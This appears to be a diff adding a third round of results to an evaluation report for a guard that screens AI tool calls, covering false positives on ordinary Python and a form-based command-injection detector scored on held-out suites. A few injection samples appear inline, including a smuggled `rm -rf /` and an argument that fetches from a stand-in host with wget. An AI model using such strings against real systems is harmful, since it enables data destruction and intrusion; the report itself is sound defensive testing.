@@ -228,6 +228,150 @@ way. The plugin alone, without the guard's normalization, flags 474 of the 730
 development programs as a prompt, in 0.9.0 and in 0.10.0. A person may paste a
 program to ask about it, and no tool runs it, so the reader was left out there.
 
+## Round 3: ordinary Python in tool calls
+
+The reader of ADR-0089 follows more of ordinary Python
+([protocol](2026-12-29-external-suites/PROTOCOL-fp-round-3.md), frozen at
+`c433d2a0` before a held-out file was fetched). "Before" is `main` at `d36fbc95`.
+`pypi-files-held-2` is new: 517 files of the 90 packages of ranks 151 to 450
+whose names fall in the held-out half. No file of it is in a development set.
+
+| Set | What is counted | Before | After |
+|---|---|---|---|
+| **`pypi-files-held-2`, 517 files** | **ordinary Python blocked, tool call, whole guard** | **117 (22.6%, 19.2 to 26.4)** | **106 (20.5%, 17.2 to 24.2)** |
+| `pypi-files-dev-2`, 575 files, tuned on | the same | 121 (21.0%) | 92 (16.0%) |
+| `redcode-exec-dev`, all 47 categories | risky programs blocked, tool call | 563 of 730 | the same 563 |
+| guard tool-call suite | attacks blocked, ordinary commands blocked | 182 of 182, 23 of 284 | the same |
+| `humaneval-code-dev` | harmless programs blocked | 1 of 97 | the same |
+
+**The target of under 5% is missed by far, and the gain is small.** 14 of the 517
+files are blocked no more and 3 are blocked anew (exact McNemar p = 0.013; the
+files of one package are not independent, so the real p is higher). On the files
+the work was done on, the gain was more than twice as large.
+
+**Do not read 27.5% to 20.5% as the gain.** The 27.5% of round 2 is of other
+packages. The reader of round 2 blocks 22.6% of these.
+
+**Why the rest is blocked.** Counts of files by what the reader says of them; a
+file can have several, and no file was opened to find out.
+
+| Reason | Files | Only reason |
+|---|---|---|
+| a path the program puts together | 23 | 9 |
+| a name put together at run time | 20 | 8 |
+| the interpreter's internals | 18 | 8 |
+| an address the program puts together | 17 | 10 |
+| a command | 12 | 3 |
+| a module the program computes | 10 | 1 |
+| a system function given to code not known | 10 | 2 |
+| a fixed address handed to a package | 9 | 7 |
+| too deep or too long to follow | 13 at most | 1 |
+
+Most of these are forms an attacker can write as easily, and letting them pass
+would let harmful programs pass. The three rounds have not brought ordinary
+Python near 5%, so this stands as a
+[known limit](../../docs/known-gaps.md#programs-in-tool-calls), with what an
+operator can do.
+
+**Time.** Half of the calls take 56 ms and one in twenty more than 0.8 s, on a
+2-CPU machine. A detector that needs more than 3 s for a call blocks it. The slowest one in a
+hundred reaches that limit after the change (3.0 s; 1.8 s before): the reader's
+budget is larger. The guard blocks 5 files, before and after, that the reader
+alone finds harmless; how many of them for time was not recorded.
+
+**Two allowances were taken back before the freeze.** Lines of a query were left
+out when a text was judged as a command, which `SELECT() { rm -rf /; }` used; and
+a text that could be code passed to an unknown package inside `globals()`. Both
+have tests. They cost one development file.
+
+**After the freeze** four repeated words became named constants, for the linter,
+and the test of the reading time was made steadier. The reader flags the same
+number of development files before and after that.
+
+## Round 3: command injection by its form, coraza-crs 0.11.0
+
+Round 2's rule for command injection gained on the list it was written from and
+nowhere else. 0.11.0 replaces it by a small shell reader that looks at the form of
+a value and not at a list of attacks
+([ADR-0090](../../docs/adr/0090-command-injection-by-form.md)). The protocol was
+committed before any rule changed, the rules were frozen at `69b8cae1`, and the
+held-out halves were run once
+([protocol](2026-12-29-external-suites/PROTOCOL-cmdi-round-3.md)). "Before" is
+0.10.0 on the same rows. No run had a failed call.
+
+**What the 21% on FuzzDB was.** Mostly a question of labels, and partly a
+weakness. Of its 1,032 rows, 933 are plain commands, nearly all of them the bare
+name of a program (`mail`, `mknod`), and 23 are a single operator or a path
+prefix. None of them breaks out of anything. The 76 injection strings are the part
+that measures a detector. 0.10.0 caught 73.3% of the held-out ones as the list
+writes them, with `{cmd}` for the command, and 57.8% with a command filled in.
+
+**The weakness was in tool calls.** An argument like `127.0.0.1; wget
+http://evil/x` was not reported there at all: the rules that know it are off in a
+tool call, where they flagged every shell command. Rounds 1 and 2 scored these
+lists as prompts only and did not see it.
+
+**Held-out halves, one run:**
+
+| Set | Scored as | 0.10.0 | 0.11.0 |
+|---|---|---|---|
+| `nuclei-cmdi-held`, 180 published flaws, **never seen** | tool call, whole guard | 98 of 179 (54.7%, 47.4 to 61.9) | 127 of 179 (70.9%, 63.9 to 77.1) |
+| `fuzzdb-cmdi-held`, injection strings, filled | tool call, whole guard | 20 of 45 (44.4%, 30.9 to 58.8) | 36 of 45 (80.0%, 66.2 to 89.1) |
+| the same | prompt | 26 of 45 (57.8%, 43.3 to 71.0) | 37 of 45 (82.2%, 68.7 to 90.7) |
+| the same, `{cmd}` left as it stands | either | 33 of 45 (73.3%, 59.0 to 84.0) | 44 of 45 (97.8%, 88.4 to 99.6) |
+| `fuzzdb-cmdi-held`, plain commands | prompt | 72 of 440 (16.4%) | the same |
+| `fuzzdb-cmdi-held`, fragments | prompt | 0 of 14 | the same |
+| **`fuzzdb-cmdi-held`, whole** | prompt | 105 of 499 (21.0%, 17.7 to 24.8) | 116 of 499 (23.2%, 19.8 to 27.1) |
+| `arg-values-held`, ordinary values, flagged | the new reader alone | - | 5 of 738 (0.7%, 0.3 to 1.6) |
+| the same | tool call, whole guard | 217 of 738 (29.4%, 26.2 to 32.8) | 220 of 738 (29.8%, 26.6 to 33.2) |
+| `nl2bash-held`, ordinary commands, flagged | tool call, whole guard | 71 of 507 (14.0%, 11.3 to 17.3) | the same |
+
+The scorecards hold the plugin alone, run once more with the frozen code after the
+table was final: 126 of 180 on `nuclei-cmdi-held`, 150 of 738 ordinary values
+flagged, and the same counts as 0.10.0 on `text-to-sql-fresh`, both `libinjection`
+halves, `patt-sqli-dev` and `redcode-exec-dev`.
+
+FuzzDB's and NL2Bash's halves are a **second look**: round 2 scored them once, as
+a total, and no row was read. `nuclei-cmdi` had not been read or scored by anyone
+here. Two of its 180 templates send the same requests and are one call.
+
+**Development halves:**
+
+| Set | Scored as | 0.10.0 | 0.11.0 |
+|---|---|---|---|
+| `nuclei-cmdi-dev` | tool call, whole guard | 104 of 170 (61.2%) | 133 of 170 (78.2%) |
+| `fuzzdb-cmdi-dev`, injection strings, filled | tool call; prompt | 17; 21 of 31 | 25; 27 of 31 |
+| `fuzzdb-cmdi-dev`, whole | prompt | 111 of 533 (20.8%) | 116 of 533 (21.8%) |
+| `patt-cmdi`, all 496 | prompt | 418 (84.3%) | 428 (86.3%) |
+| the same | tool call, whole guard | 374 (75.4%) | 421 (84.9%) |
+| `arg-values-dev`, flagged | the new reader alone | - | 5 of 676 (0.7%) |
+| the same | tool call, whole guard | 174 of 676 (25.7%) | 179 of 676 (26.5%) |
+| `nl2bash-dev`; `humaneval-code-dev`, flagged | tool call, whole guard | 79 of 493; 1 of 97 | the same |
+| `text-to-sql-benign-dev`, `deepset-benign`, `jailbreak-benign`, flagged | the detector | 51 of 2,864; 0 of 56; 0 of 123 | the same |
+| guard tool-call suite | whole guard | 182 of 182 attacks, 23 of 284 ordinary | the same |
+
+**Targets.** All met: at least 70% on both sets of held-out injections, no loss on
+`patt-cmdi` (which has no held-out half: round 2 read all of it), the new reader
+under 2% on ordinary values, no benign figure up by more than 0.5 points on a
+held-out half. On `arg-values-dev` the whole guard went up by 0.7 points. The
+target on `nuclei-cmdi` is met by the count and not by the interval, which
+begins at 63.9%.
+
+**What the unseen set shows.** The gain is 16 points there and 17 on the
+development half, so it does carry over. The level is lower, 71% against 78%. Of
+the 37 missed development templates 18 send nothing for a shell (a check that a
+page exists, a Java object, an upload), 15 send a plain command to a parameter that
+is run, 2 hide the command in base64, one names its parameter `cmd`, and one is
+read as a list of names (`flamegraph;id;false`). A detector of the form cannot see
+the first 33, so 100% is not reachable on this set.
+
+**The rule set flags ordinary values with shell characters by itself.** 217 of
+738, before and after: 95 of 100 regular expressions, 60 of 150 Markdown pages
+about commands, 30 of 150 sentences about commands, 24 of 150 configuration
+strings, 6 of 150 log lines, 2 of 38 URLs. That was not known and is not changed
+here. The five the new reader adds are command lines in a neutral argument
+(`cd app && yarn build > output.txt`) and commands quoted in a short sentence.
+
 ## What changes in `cigua coverage`
 
 With ml-detectors and coraza-crs deployed, CG-DLP-001, CG-TOX-001,
